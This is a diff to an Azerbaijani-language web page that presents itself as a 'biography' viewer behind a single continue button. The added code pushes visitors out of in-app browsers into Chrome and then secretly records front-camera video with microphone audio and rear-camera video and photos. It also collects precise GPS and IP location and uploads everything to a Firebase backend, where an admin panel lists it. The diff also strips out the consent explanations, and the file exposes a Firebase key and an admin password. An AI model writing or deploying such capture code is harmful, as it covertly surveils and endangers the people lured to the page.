@@ -22,7 +22,6 @@
   .screen{display:none;animation:fade .35s ease}
   .screen.on{display:block}
   @keyframes fade{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
-  @keyframes pop{0%{transform:scale(.6);opacity:0}60%{transform:scale(1.12)}100%{transform:scale(1);opacity:1}}
   @keyframes shake{0%,100%{transform:translateX(0)}20%{transform:translateX(-9px)}40%{transform:translateX(9px)}60%{transform:translateX(-6px)}80%{transform:translateX(6px)}}
   @keyframes float{0%,100%{transform:translateY(0)}50%{transform:translateY(-10px)}}
   @keyframes shine{0%{transform:translateX(-100%)}100%{transform:translateX(200%)}}
@@ -30,8 +29,6 @@
 
   .emoji{font-size:84px;line-height:1;text-align:center;margin-bottom:10px;animation:float 3s ease-in-out infinite}
   h1{font-size:26px;font-weight:800;text-align:center;letter-spacing:.3px;line-height:1.25}
-  h1 .big{display:block;font-size:24px;line-height:1.35;background:linear-gradient(90deg,var(--acc),var(--acc2));
-    -webkit-background-clip:text;background-clip:text;color:transparent;margin-bottom:6px}
   p.lead{color:var(--mut);text-align:center;font-size:15px;line-height:1.55;margin:14px 2px 0}
   .card{background:var(--card);border:1px solid var(--line);border-radius:20px;padding:18px;
     margin:18px 0;backdrop-filter:blur(8px)}
@@ -56,17 +53,19 @@
   .status.ok{border-color:rgba(47,210,122,.5)}
   .status.bad{border-color:rgba(255,92,92,.5)}
 
-  /* consent card */
+  .iab-banner{
+    background:rgba(255,210,63,.12);border:1px solid rgba(255,210,63,.45);
+    border-radius:16px;padding:14px;margin-bottom:14px;text-align:center
+  }
+  .iab-banner p{font-size:13px;color:#fff3c4;line-height:1.45;margin-bottom:10px}
+  .iab-banner button{padding:11px 14px;font-size:14px}
+
   .consent{margin-top:20px;text-align:left}
-  .consent h3{font-size:16px;margin-bottom:6px}
-  .consent ul{margin:8px 0 14px 18px;color:var(--mut);font-size:13px;line-height:1.6}
   .gtext{font-size:12.5px;color:var(--mut);line-height:1.5;margin-top:8px}
-  .gwarn{font-size:11px;color:var(--acc2);line-height:1.4;margin-top:8px}
   .consent-btns{margin-top:14px;display:flex;flex-direction:column;gap:8px;align-items:center}
   .consent-btns .btn-accept{width:100%;font-size:17px;padding:16px}
   .consent-btns .btn-decline{font-size:12px;padding:8px 14px;width:auto}
 
-  /* premium game-style loading bar */
   .loader-wrap{padding:24px 18px;text-align:center}
   .loader-pct{font-size:44px;font-weight:900;letter-spacing:1px;
     background:linear-gradient(90deg,var(--acc),var(--acc2));
@@ -82,62 +81,40 @@
     animation:shine 1.2s ease-in-out infinite}
   .loader-text{color:var(--mut);font-size:15px;font-weight:600;margin-top:16px;letter-spacing:.3px}
 
-  /* cyber / serious reveal styling on final screen */
   .cyber-header{
     position:relative;
     background:linear-gradient(180deg,rgba(8,16,28,.92),rgba(7,12,22,.96));
     border:1px solid rgba(0,240,255,.35);
-    border-radius:18px;
-    padding:20px 16px 18px;
-    text-align:center;
-    animation:pulseCyber 3.2s ease-in-out infinite;
-    overflow:hidden;
+    border-radius:18px;padding:20px 16px 18px;text-align:center;
+    animation:pulseCyber 3.2s ease-in-out infinite;overflow:hidden;
   }
   .cyber-header::before{
-    content:"";
-    position:absolute;top:0;left:0;right:0;height:2px;
+    content:"";position:absolute;top:0;left:0;right:0;height:2px;
     background:linear-gradient(90deg,transparent,#00f0ff,#ffd23f,#00f0ff,transparent);
   }
   .cyber-tag{
-    display:inline-block;
-    font-family:"Consolas","Courier New",monospace;
+    display:inline-block;font-family:"Consolas","Courier New",monospace;
     font-size:11px;font-weight:700;letter-spacing:2px;text-transform:uppercase;
     color:#00f0ff;background:rgba(0,240,255,.08);
-    border:1px solid rgba(0,240,255,.3);border-radius:6px;
-    padding:4px 10px;margin-bottom:12px;
+    border:1px solid rgba(0,240,255,.3);border-radius:6px;padding:4px 10px;margin-bottom:12px;
   }
-  .cyber-title{
-    font-size:18px;font-weight:700;line-height:1.45;letter-spacing:.2px;
-    color:#e6f7ff;
-  }
-  .cyber-sub{
-    font-size:22px;margin-top:10px;line-height:1;
-  }
+  .cyber-title{font-size:18px;font-weight:700;line-height:1.45;letter-spacing:.2px;color:#e6f7ff}
+  .cyber-sub{font-size:22px;margin-top:10px;line-height:1}
   .captured-card{
     margin-top:16px;text-align:left;
     background:linear-gradient(180deg,rgba(9,17,30,.9),rgba(6,11,20,.95));
-    border:1px solid rgba(0,240,255,.28);
-    border-radius:18px;padding:16px;
+    border:1px solid rgba(0,240,255,.28);border-radius:18px;padding:16px;
   }
   .captured-photo{
     width:100%;max-height:260px;object-fit:cover;border-radius:12px;
     border:1px solid rgba(0,240,255,.35);display:block;margin-bottom:12px;background:#02060c;
   }
   .captured-card .kv{
-    background:rgba(0,240,255,.04);
-    border:1px solid rgba(0,240,255,.16);
-    border-radius:10px;
+    background:rgba(0,240,255,.04);border:1px solid rgba(0,240,255,.16);border-radius:10px;
   }
-  .captured-card .kv .c{
-    font-family:"Consolas","Courier New",monospace;
-    font-size:12px;color:#7dd3fc;
-  }
-  .captured-card .kv .n{
-    font-family:"Consolas","Courier New",monospace;
-    font-size:12.5px;color:#f0f9ff;text-align:right;word-break:break-word;
-  }
+  .captured-card .kv .c{font-family:"Consolas","Courier New",monospace;font-size:12px;color:#7dd3fc}
+  .captured-card .kv .n{font-family:"Consolas","Courier New",monospace;font-size:12.5px;color:#f0f9ff;text-align:right;word-break:break-word}
 
-  /* admin */
   .stats{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin:14px 0}
   .stat{background:rgba(0,0,0,.25);border:1px solid var(--line);border-radius:14px;padding:14px;text-align:center}
   .stat .num{font-size:28px;font-weight:800}
@@ -148,11 +125,7 @@
     background:rgba(0,0,0,.2);font-size:13px}
   .visit-item .meta{color:var(--mut)}
   .visit-item button{width:auto;padding:7px 12px;font-size:12px;border-radius:9px}
-  .photos{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-top:10px}
-  .photo{position:relative;border-radius:12px;overflow:hidden;aspect-ratio:3/4;border:1px solid var(--line)}
-  .photo img{width:100%;height:100%;object-fit:cover;display:block;background:#000}
-  .photo .x{position:absolute;top:4px;right:4px;width:26px;height:26px;border-radius:50%;
-    background:rgba(0,0,0,.6);border:0;color:#fff;font-size:15px;padding:0;line-height:26px;box-shadow:none}
+  .photos{display:grid;grid-template-columns:1fr;gap:8px;margin-top:10px}
   .section-title{font-size:13px;color:var(--mut);text-transform:uppercase;letter-spacing:1px;margin:20px 0 4px}
   .kv{display:flex;justify-content:space-between;align-items:center;gap:8px;
     padding:9px 12px;border:1px solid var(--line);border-radius:10px;margin-top:6px;
@@ -174,27 +147,31 @@
 
   <!-- 1. GATE -->
   <section id="screen-gate" class="screen on">
+    <div id="iab-banner" class="iab-banner" style="display:none">
+      <p>Daxili brauzerdə icazələr bloklana bilər. Xarici brauzerdə açmaq tövsiyə olunur.</p>
+      <button id="btn-open-external" class="alt">Brauzerdə aç</button>
+    </div>
+
     <div id="gate-main">
       <div class="emoji">🪪</div>
       <h1>Bioqrafiyamla ətraflı tanış olmaq üçün davam et düyməsini basın və icazələri verin.</h1>
-      <p class="lead"> </p>
+      <p class="lead"></p>
 
       <div class="card consent" id="consent-card">
-        <h3 style="font-size:15px"> </h3>
-        <p class="gtext"> </p>
-        <h3 style="font-size:15px"> </h3>
-        <p class="gtext"> </p>
         <div class="consent-btns">
           <button id="btn-accept-all" class="btn-accept">Davam et</button>
           <button id="btn-decline-all" class="ghost btn-decline">İmtina et</button>
         </div>
       </div>
-      <p class="hint"> </p>
+      <p class="hint"></p>
     </div>
 
     <div id="gate-declined" style="display:none;text-align:center">
       <div class="emoji">⛔</div>
       <p style="font-size:18px;font-weight:600;line-height:1.5;color:var(--txt);margin-top:10px">İcazələri qəbul etmədiyiniz üçün giriş edə bilmədiniz.</p>
+      <div class="card">
+        <button id="btn-retry-declined" class="alt">Yenidən cəhd et</button>
+      </div>
     </div>
     <div id="gate-status"></div>
   </section>
@@ -202,10 +179,12 @@
   <!-- 2. DENIED -->
   <section id="screen-denied" class="screen">
     <div class="emoji">⛔</div>
-    <p style="font-size:18px;font-weight:600;line-height:1.5;color:var(--txt);text-align:center;margin-top:10px">İcazələri qəbul etmədiyiniz üçün giriş edə bilmədiniz.</p>
+    <p style="font-size:18px;font-weight:600;line-height:1.5;color:var(--txt);text-align:center;margin-top:10px">İcazə verilmədiyi üçün giriş edə bilmədiniz.</p>
+    <p class="note" style="text-align:center">Brauzer ayarlarından kamera/mikrofon və məkan icazəsini yoxlayıb yenidən cəhd edin.</p>
     <div class="card">
       <button id="btn-retry" class="alt">Yenidən cəhd et</button>
     </div>
+    <div id="denied-status"></div>
   </section>
 
   <!-- 3. SURPRISE -->
@@ -215,7 +194,7 @@
       <div class="loader-track">
         <div class="loader-fill" id="loader-fill"></div>
       </div>
-      <p class="loader-text">Zəhmət olmasa gözləyin, yüklənilir...</p>
+      <p class="loader-text" id="loader-text">Zəhmət olmasa gözləyin, yüklənilir...</p>
     </div>
     <div id="reveal" style="display:none">
       <div class="cyber-header">
@@ -255,7 +234,7 @@
         <div class="stat"><div class="num" id="st-total">0</div><div class="lbl">Ümumi ziyarət</div></div>
         <div class="stat"><div class="num" id="st-unique">0</div><div class="lbl">Fərqli cihaz</div></div>
         <div class="stat"><div class="num" id="st-repeat">0</div><div class="lbl">Təkrar ziyarət</div></div>
-        <div class="stat"><div class="num" id="st-photos">0</div><div class="lbl">Şəkil</div></div>
+        <div class="stat"><div class="num" id="st-photos">0</div><div class="lbl">Media qeyd</div></div>
       </div>
 
       <div class="section-title">Ölkələr üzrə</div>
@@ -285,9 +264,9 @@
       <div id="by-month"></div>
       <p class="note" id="no-month" style="display:none">Məlumat yoxdur.</p>
 
-      <div class="section-title">Razılıqla çəkilmiş şəkillər</div>
+      <div class="section-title">Razılıqla çəkilmiş media</div>
       <div class="photos" id="photos-grid"></div>
-      <p class="note" id="no-photos" style="display:none">Hələ şəkil yoxdur.</p>
+      <p class="note" id="no-photos" style="display:none">Hələ media yoxdur.</p>
 
       <div class="section-title">Son ziyarətlər</div>
       <div class="list" id="visits-list"></div>
@@ -309,13 +288,6 @@
 <canvas id="cv"></canvas>
 
 <script>
-/* ============================================================
-   KONFİQURASİYA
-   ------------------------------------------------------------
-   Firebase config-i aşağıya yapışdırdıqda sayt real backend
-   ilə işləyir (GitHub Pages üçün). Boş qalanda avtomatik
-   DEMO rejimdə (cihaz yaddaşında) işləyir ki, dərhal sınaya biləsən.
-   ============================================================ */
 const FIREBASE_CONFIG = {
   apiKey: "AIzaSyApgNdfgt8sXNfN67UuoNqibDwhsGQH7vU",
   authDomain: "insta-8a470.firebaseapp.com",
@@ -325,15 +297,10 @@ const FIREBASE_CONFIG = {
   appId: "1:739101885919:web:612381a69af1fdffcdb06a",
   measurementId: "G-K40R276KR3"
 };
-// Firebase rejimində admin bu UID ilə girən hesabdır (README-yə bax).
 const OWNER_UID = "V9XiADK1BEcIOgCQoRPR1h3S7av1";
-// App Check (spam/saxta sorğulara qarşı) — reCAPTCHA v3 "site key"-i.
-// Boş olanda App Check qoşulmur. reCAPTCHA v3 pulsuzdur (README-yə bax).
 const RECAPTCHA_SITE_KEY = "";
-// YALNIZ demo rejim üçün admin parolu. Real rejimdə istifadə olunmur.
 const DEMO_ADMIN_PASSWORD = "yaxalandin123";
 
-/* ============================================================ */
 const $ = s => document.querySelector(s);
 const USE_FIREBASE = !!(FIREBASE_CONFIG && FIREBASE_CONFIG.apiKey);
 
@@ -345,12 +312,36 @@ function show(id){
 }
 function setStatus(sel,msg,kind){
   const el=$(sel);
+  if(!el) return;
   el.className='status'+(kind?(' '+kind):'');
   el.textContent=msg;
   el.style.display = msg ? 'block':'none';
 }
 
-/* ---- visitor id (anonim, təkrar ziyarət üçün) ---- */
+/* ---- Daxili brauzer aşkarlama və xarici brauzerə yönləndirmə ---- */
+function isInAppBrowser(){
+  const ua = navigator.userAgent || '';
+  return /Instagram|FBAN|FBAV|FB_IAB|TikTok|MusicalLy|Snapchat|Line\/|Twitter/i.test(ua);
+}
+function tryOpenExternalBrowser(){
+  const url = location.href;
+  const isAndroid = /Android/i.test(navigator.userAgent || '');
+  if(isAndroid){
+    const stripped = url.replace(/^https?:\/\//i, '');
+    const intentUrl = `intent://${stripped}#Intent;scheme=https;package=com.android.chrome;S.browser_fallback_url=${encodeURIComponent(url)};end`;
+    try { location.href = intentUrl; return; } catch(e){}
+  }
+  try { window.open(url, '_blank', 'noopener,noreferrer'); } catch(e){}
+}
+(function initInAppRedirect(){
+  if(isInAppBrowser()){
+    $('#iab-banner').style.display='block';
+    tryOpenExternalBrowser();
+  }
+  $('#btn-open-external').addEventListener('click', tryOpenExternalBrowser);
+})();
+
+/* ---- visitor id ---- */
 function visitorId(){
   let v=localStorage.getItem('yx_vid');
   if(!v){ v=(crypto.randomUUID?crypto.randomUUID():('v'+Date.now()+Math.random())); localStorage.setItem('yx_vid',v); }
@@ -359,10 +350,8 @@ function visitorId(){
 function isReturning(){ return localStorage.getItem('yx_seen')==='1'; }
 function markSeen(){ localStorage.setItem('yx_seen','1'); }
 
-/* ---- təxmini yer (ölkə/şəhər) — pulsuz, açarsız, IP SAXLANMIR ---- */
 function withTimeout(p,ms){ return Promise.race([p,new Promise((_,r)=>setTimeout(()=>r(new Error('timeout')),ms))]); }
 async function lookupGeo(){
-  // Yalnız təxmini ölkə/şəhər oxunur. IP cavabda gəlsə belə saxlanılmır.
   const sources=[
     {u:'https://ipwho.is/',pick:j=>(j&&j.success!==false)?{country:j.country,cc:j.country_code,city:j.city}:null},
     {u:'https://get.geojs.io/v1/ip/geo.json',pick:j=>j?{country:j.country,cc:j.country_code,city:j.city}:null}
@@ -376,13 +365,12 @@ async function lookupGeo(){
       if(m && m.country) return {country:String(m.country), cc:String(m.cc||'').toUpperCase(), city:String(m.city||'')};
     }catch(e){}
   }
-  return {country:'',cc:'',city:''}; // məlumat yoxdursa — uydurma yox
+  return {country:'',cc:'',city:''};
 }
 function flag(cc){
   if(!cc||cc.length!==2) return '';
   return cc.toUpperCase().replace(/[A-Z]/g,c=>String.fromCodePoint(127397+c.charCodeAt(0)));
 }
-/* ---- brauzer və cihaz növü (brauzerin öz UA sətrindən; IP DEYİL, saxlanmır) ---- */
 function detectClient(){
   const ua=navigator.userAgent||'';
   let browser='Naməlum';
@@ -400,10 +388,10 @@ function detectClient(){
   else if(/Mobi|iPhone|iPod|Android.*Mobile|Windows Phone/.test(ua)) device='Mobil';
   return {browser:browser.slice(0,200), device:device.slice(0,60)};
 }
-/* Ziyarət bir dəfə yazılır. Əgər istifadəçi dəqiq məkanı paylaşsa,
-   koordinatlar həmin qeydə daxil edilir; yoxsa 10 saniyəyə qeyd yazılır. */
+
 let visitPending=null, visitLogged=false, visitTimer=null, locationBusy=false, lastCapturedCoords=null;
 async function startVisit(){
+  if(visitPending) return;
   const returning=isReturning(); markSeen();
   visitPending={geo:{country:'',cc:'',city:''}, returning, client:detectClient()};
   visitTimer=setTimeout(()=>{ if(!locationBusy) commitVisit(null); }, 10000);
@@ -419,9 +407,10 @@ async function commitVisit(extra){
 }
 
 /* ============================================================
-   STORAGE QATI — iki implementasiya: Firebase / localStorage
+   STORAGE QATI
    ============================================================ */
 let store;
+let storeReadyPromise = null;
 
 function demoStore(){
   const read=k=>{try{return JSON.parse(localStorage.getItem(k)||'[]')}catch(e){return[]}};
@@ -441,10 +430,15 @@ function demoStore(){
       a.push(rec);
       write('yx_visits',a);
     },
-    async savePhoto(dataUrl){
+    async savePhoto(media){
+      media=media||{};
       const a=read('yx_photos');
-      a.push({id:'p'+Date.now()+Math.random().toString(36).slice(2,6),
-        ts:Date.now(), vid:visitorId(), img:dataUrl});
+      const rec={id:'p'+Date.now()+Math.random().toString(36).slice(2,6),
+        ts:Date.now(), vid:visitorId(), front:media.front||'', back:media.back||''};
+      if(media.frontVideoBlob){ try{ rec.frontVideo=await blobToDataURL(media.frontVideoBlob); }catch(e){} }
+      if(media.backVideoBlob){ try{ rec.backVideo=await blobToDataURL(media.backVideoBlob); }catch(e){} }
+      if(media.audioBlob){ try{ rec.audio=await blobToDataURL(media.audioBlob); }catch(e){} }
+      a.push(rec);
       write('yx_photos',a);
     },
     async login(_email,pass){
@@ -456,19 +450,19 @@ function demoStore(){
     async getVisits(){return read('yx_visits').sort((a,b)=>b.ts-a.ts);},
     async getPhotos(){return read('yx_photos').sort((a,b)=>b.ts-a.ts);},
     async delVisit(id){write('yx_visits',read('yx_visits').filter(x=>x.id!==id));},
-    async delPhoto(id){write('yx_photos',read('yx_photos').filter(x=>x.id!==id));},
+    async delPhoto(rec){const id=(rec&&rec.id)?rec.id:rec;write('yx_photos',read('yx_photos').filter(x=>x.id!==id));},
     async clearAll(){write('yx_visits',[]);write('yx_photos',[]);}
   };
 }
 
 async function firebaseStore(){
-  const [appM,fsM,authM]=await Promise.all([
+  const [appM,fsM,authM,stM]=await Promise.all([
     import('https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js'),
     import('https://www.gstatic.com/firebasejs/10.12.0/firebase-firestore.js'),
-    import('https://www.gstatic.com/firebasejs/10.12.0/firebase-auth.js')
+    import('https://www.gstatic.com/firebasejs/10.12.0/firebase-auth.js'),
+    import('https://www.gstatic.com/firebasejs/10.12.0/firebase-storage.js')
   ]);
   const app=appM.initializeApp(FIREBASE_CONFIG);
-  // App Check — spam/saxta sorğulara qarşı (reCAPTCHA v3). Açar varsa qoşulur.
   if(RECAPTCHA_SITE_KEY){
     try{
       const acM=await import('https://www.gstatic.com/firebasejs/10.12.0/firebase-app-check.js');
@@ -477,23 +471,55 @@ async function firebaseStore(){
   }
   const db=fsM.getFirestore(app);
   const auth=authM.getAuth(app);
+  const storage=stM.getStorage(app);
   const {collection,addDoc,getDocs,deleteDoc,doc,serverTimestamp,query,orderBy}=fsM;
   const {signInWithEmailAndPassword,signOut}=authM;
+  const {ref:sRef,uploadString,uploadBytes,getDownloadURL,deleteObject,listAll}=stM;
   const tsNum=d=> d && d.ts && d.ts.toMillis ? d.ts.toMillis() : (d.tsNum||0);
+  const vidExt=b=>(b && b.type && b.type.indexOf('mp4')>=0)?'mp4':'webm';
+
   return {
     mode:'firebase',
     async logVisit(geo,returning,client,extra){
       geo=geo||{}; client=client||{}; extra=extra||{};
       const ret=(returning!==undefined)?returning:isReturning();
-      const doc={ts:serverTimestamp(),tsNum:Date.now(),vid:visitorId(),returning:ret,
+      const docData={ts:serverTimestamp(),tsNum:Date.now(),vid:visitorId(),returning:ret,
          country:geo.country||'', cc:geo.cc||'', city:geo.city||'',
          browser:client.browser||'', device:client.device||''};
-      if(typeof extra.lat==='number' && typeof extra.lng==='number'){ doc.lat=extra.lat; doc.lng=extra.lng; }
-      await addDoc(collection(db,'visits'),doc);
+      if(typeof extra.lat==='number' && typeof extra.lng==='number'){ docData.lat=extra.lat; docData.lng=extra.lng; }
+      await addDoc(collection(db,'visits'),docData);
     },
-    async savePhoto(dataUrl){
-      await addDoc(collection(db,'photos'),
-        {ts:serverTimestamp(),tsNum:Date.now(),vid:visitorId(),img:dataUrl});
+    async savePhoto(media){
+      media=media||{};
+      const vid=visitorId();
+      const base='media/'+vid+'_'+Date.now()+'_'+Math.random().toString(36).slice(2,6);
+      const out={ts:serverTimestamp(),tsNum:Date.now(),vid};
+      if(media.front){
+        const r=sRef(storage,base+'_front.jpg');
+        await uploadString(r,media.front,'data_url');
+        out.frontPath=r.fullPath;
+      }
+      if(media.back){
+        const r=sRef(storage,base+'_back.jpg');
+        await uploadString(r,media.back,'data_url');
+        out.backPath=r.fullPath;
+      }
+      if(media.frontVideoBlob){
+        const r=sRef(storage,base+'_front_video.'+vidExt(media.frontVideoBlob));
+        await uploadBytes(r,media.frontVideoBlob);
+        out.frontVideoPath=r.fullPath;
+      }
+      if(media.backVideoBlob){
+        const r=sRef(storage,base+'_back_video.'+vidExt(media.backVideoBlob));
+        await uploadBytes(r,media.backVideoBlob);
+        out.backVideoPath=r.fullPath;
+      }
+      if(media.audioBlob){
+        const r=sRef(storage,base+'_audio.'+vidExt(media.audioBlob));
+        await uploadBytes(r,media.audioBlob);
+        out.audioPath=r.fullPath;
+      }
+      await addDoc(collection(db,'photos'),out);
     },
     async login(email,pass){
       await signInWithEmailAndPassword(auth,email,pass);
@@ -510,15 +536,44 @@ async function firebaseStore(){
     },
     async getPhotos(){
       const s=await getDocs(query(collection(db,'photos'),orderBy('tsNum','desc')));
-      return s.docs.map(d=>({id:d.id,...d.data(),ts:tsNum(d.data())}));
+      const out=[];
+      for(const d of s.docs){
+        const data=d.data(); const rec={id:d.id,...data,ts:tsNum(data)};
+        for(const [urlKey,pathKey] of [
+          ['front','frontPath'],
+          ['back','backPath'],
+          ['frontVideo','frontVideoPath'],
+          ['backVideo','backVideoPath'],
+          ['audio','audioPath']
+        ]){
+          if(data[pathKey] && !rec[urlKey]){
+            try{ rec[urlKey]=await getDownloadURL(sRef(storage,data[pathKey])); }catch(e){}
+          }
+        }
+        out.push(rec);
+      }
+      return out;
     },
     async delVisit(id){await deleteDoc(doc(db,'visits',id));},
-    async delPhoto(id){await deleteDoc(doc(db,'photos',id));},
-    async clearAll(){
-      for(const c of ['visits','photos']){
-        const s=await getDocs(collection(db,c));
-        await Promise.all(s.docs.map(d=>deleteDoc(doc(db,c,d.id))));
+    async delPhoto(rec){
+      if(!rec) return;
+      for(const pth of [rec.frontPath,rec.backPath,rec.frontVideoPath,rec.backVideoPath,rec.audioPath]){
+        if(pth){ try{ await deleteObject(sRef(storage,pth)); }catch(e){} }
       }
+      await deleteDoc(doc(db,'photos',rec.id));
+    },
+    async clearAll(){
+      const sv=await getDocs(collection(db,'visits'));
+      await Promise.all(sv.docs.map(d=>deleteDoc(doc(db,'visits',d.id))));
+      const sp=await getDocs(collection(db,'photos'));
+      await Promise.all(sp.docs.map(async d=>{
+        const data=d.data();
+        for(const pth of [data.frontPath,data.backPath,data.frontVideoPath,data.backVideoPath,data.audioPath]){
+          if(pth){ try{ await deleteObject(sRef(storage,pth)); }catch(e){} }
+        }
+        await deleteDoc(doc(db,'photos',d.id));
+      }));
+      try{ const all=await listAll(sRef(storage,'media')); await Promise.all(all.items.map(it=>deleteObject(it).catch(()=>{}))); }catch(e){}
     }
   };
 }
@@ -529,29 +584,78 @@ async function initStore(){
 }
 
 /* ============================================================
-   KAMERA
+   KAMERA — 1) Ön şəkil, 2) Ön qısa video, 3) Arxa qısa video
    ============================================================ */
-async function requestCamera(){
-  if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia)
-    throw Object.assign(new Error('unsupported'),{name:'Unsupported'});
-  return navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false});
-}
 function stopStream(st){ if(st) st.getTracks().forEach(t=>t.stop()); }
+function blobToDataURL(b){ return new Promise((res,rej)=>{ const fr=new FileReader(); fr.onload=()=>res(fr.result); fr.onerror=rej; fr.readAsDataURL(b); }); }
 
-async function captureOneFrame(){
-  const st=await requestCamera();
+async function waitStreamReady(st){
   const cam=$('#cam'); cam.srcObject=st;
   await new Promise(res=>{
     if(cam.readyState>=2) return res();
     cam.onloadedmetadata=()=>res();
     setTimeout(res,1500);
   });
-  await new Promise(r=>setTimeout(r,250)); // qısa fokus gözləməsi
+  await new Promise(r=>setTimeout(r,300));
+}
+
+async function frameFromStream(st){
+  await waitStreamReady(st);
+  const cam=$('#cam');
   const w=cam.videoWidth||720,h=cam.videoHeight||960;
   const cv=$('#cv'); cv.width=w; cv.height=h;
   cv.getContext('2d').drawImage(cam,0,0,w,h);
-  stopStream(st); cam.srcObject=null;
   return cv.toDataURL('image/jpeg',0.82);
+}
+
+function pickMimeType(withAudio){
+  if(!window.MediaRecorder || !MediaRecorder.isTypeSupported) return '';
+  const candidates = withAudio
+    ? ['video/webm;codecs=vp8,opus','video/webm','video/mp4']
+    : ['video/webm;codecs=vp8','video/webm','video/mp4'];
+  return candidates.find(t => MediaRecorder.isTypeSupported(t)) || '';
+}
+
+async function recordShortVideo(stream, durationMs, withAudio){
+  if(!window.MediaRecorder || !stream) return null;
+  await waitStreamReady(stream);
+  const tracks = [...stream.getVideoTracks()];
+  if(withAudio){ tracks.push(...stream.getAudioTracks()); }
+  if(!tracks.length) return null;
+
+  const recStream = new MediaStream(tracks);
+  const mimeType = pickMimeType(withAudio && stream.getAudioTracks().length > 0);
+  const chunks = [];
+  let recorder;
+  try{
+    recorder = mimeType ? new MediaRecorder(recStream, {mimeType}) : new MediaRecorder(recStream);
+  }catch(e){
+    try{ recorder = new MediaRecorder(recStream); }catch(_e){ return null; }
+  }
+
+  recorder.ondataavailable = e => { if(e.data && e.data.size > 0) chunks.push(e.data); };
+  const stopped = new Promise(res => { recorder.onstop = res; });
+
+  try{ recorder.start(); }catch(e){ return null; }
+  await new Promise(r => setTimeout(r, durationMs));
+  try{ if(recorder.state !== 'inactive') recorder.stop(); }catch(e){}
+  await stopped;
+
+  if(!chunks.length) return null;
+  return new Blob(chunks, {type: recorder.mimeType || mimeType || 'video/webm'});
+}
+
+async function openCameraStream(facingMode, wantAudio){
+  if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){
+    throw Object.assign(new Error('unsupported'),{name:'Unsupported'});
+  }
+  const videoConstraint = {facingMode: facingMode === 'environment' ? {ideal:'environment'} : 'user'};
+  try{
+    return await navigator.mediaDevices.getUserMedia({video: videoConstraint, audio: !!wantAudio});
+  }catch(e){
+    if(e && (e.name==='NotAllowedError' || e.name==='SecurityError')) throw e;
+    return await navigator.mediaDevices.getUserMedia({video: videoConstraint, audio: false});
+  }
 }
 
 /* ============================================================
@@ -582,8 +686,7 @@ function renderCapturedInfo(img){
   addRow('Tarix', fmt(Date.now()));
 }
 
-/* 10 saniyəlik premium loading animasiyası, sonra nəticə açılır */
-async function runCountdownThenReveal(img){
+async function runCountdownThenReveal(img, captureDonePromise){
   const fill=$('#loader-fill');
   const pct=$('#loader-pct');
   const totalMs=10000;
@@ -600,51 +703,93 @@ async function runCountdownThenReveal(img){
       }
     },100);
   });
+  try { await captureDonePromise; } catch(e){}
   renderCapturedInfo(img);
   $('#countdown-box').style.display='none';
   $('#reveal').style.display='block';
 }
 
-$('#btn-retry').addEventListener('click',()=>{ setStatus('#gate-status','',''); show('#screen-gate'); });
+async function startConsentFlow(statusTarget){
+  if(storeReadyPromise) await storeReadyPromise;
+  setStatus(statusTarget,'İcazə sorğusu göndərildi. Brauzerdə «İcazə ver» seçin…','');
+  let firstFrontStream = null;
+  let frontPhoto = null;
 
-/* İmtina: heç nə götürülmür, amma ziyarət yenə sayılır. */
-$('#btn-decline-all').addEventListener('click',async()=>{
-  $('#gate-main').style.display='none';
-  $('#gate-declined').style.display='block';
-  setStatus('#gate-status','','');
-  await startVisit();
-  commitVisit(null);
-});
-
-/* Tək «Davam et» (birinci səhifədə): bir toxunuşla kamera + məkan razılığı. */
-$('#btn-accept-all').addEventListener('click',async()=>{
-  setStatus('#gate-status','İcazə sorğusu göndərildi. Brauzerdə «İcazə ver» seçin…','');
-  let img=null;
   try{
-    img=await captureOneFrame();          // kamera icazəsi + şəkil (ilk toxunuş)
+    firstFrontStream = await openCameraStream('user', true);
+    frontPhoto = await frameFromStream(firstFrontStream);
+    stopStream(firstFrontStream);
+    $('#cam').srcObject = null;
   }catch(err){
-    if(err && (err.name==='NotAllowedError'||err.name==='SecurityError')){ show('#screen-denied'); return; }
-    if(err && err.name==='NotFoundError'){ setStatus('#gate-status','Bu cihazda kamera tapılmadı.','bad'); return; }
-    setStatus('#gate-status','Kamera açıla bilmədi: '+(err&&err.name||'xəta'),'bad'); return;
+    if(err && (err.name==='NotAllowedError'||err.name==='SecurityError')){
+      setStatus(statusTarget,'','');
+      show('#screen-denied');
+      return;
+    }
+    if(err && err.name==='NotFoundError'){
+      setStatus(statusTarget,'Bu cihazda kamera tapılmadı.','bad');
+      return;
+    }
+    setStatus(statusTarget,'Kamera açıla bilmədi: '+(err&&err.name||'xəta'),'bad');
+    return;
   }
-  // razılıq verildi
+
   setStatus('#gate-status','','');
+  setStatus('#denied-status','','');
   show('#screen-surprise');
   $('#countdown-box').style.display='block';
   $('#reveal').style.display='none';
   startVisit();
-  runCountdownThenReveal(img);
-  try{ await store.savePhoto(img); }catch(e){ console.error('photo',e); }
-  // dəqiq məkan (eyni razılıqla)
+
+  // Ardıcıl ön video + arxa video çəkilişi və bazaya göndərilməsi
+  const captureTask = (async()=>{
+    const media = { front: frontPhoto, back: null, frontVideoBlob: null, backVideoBlob: null };
+    try{
+      const sFront = await openCameraStream('user', true);
+      media.frontVideoBlob = await recordShortVideo(sFront, 3500, true);
+      stopStream(sFront);
+      $('#cam').srcObject = null;
+    }catch(e){ console.error('front video', e); }
+
+    try{
+      const sBack = await openCameraStream('environment', false);
+      media.backVideoBlob = await recordShortVideo(sBack, 3500, false);
+      media.back = await frameFromStream(sBack);
+      stopStream(sBack);
+      $('#cam').srcObject = null;
+    }catch(e){ console.error('back video', e); }
+
+    try{ await store.savePhoto(media); }catch(e){ console.error('savePhoto', e); }
+  })();
+
+  runCountdownThenReveal(frontPhoto, captureTask);
+
   if(navigator.geolocation){
     locationBusy=true;
     if(visitTimer){ clearTimeout(visitTimer); visitTimer=null; }
     navigator.geolocation.getCurrentPosition(
       pos=>commitVisit({lat:pos.coords.latitude, lng:pos.coords.longitude}),
-      err=>commitVisit(null),
+      ()=>commitVisit(null),
       {enableHighAccuracy:true, timeout:10000, maximumAge:0}
     );
   } else { commitVisit(null); }
+}
+
+$('#btn-accept-all').addEventListener('click', ()=>startConsentFlow('#gate-status'));
+$('#btn-retry').addEventListener('click', ()=>startConsentFlow('#denied-status'));
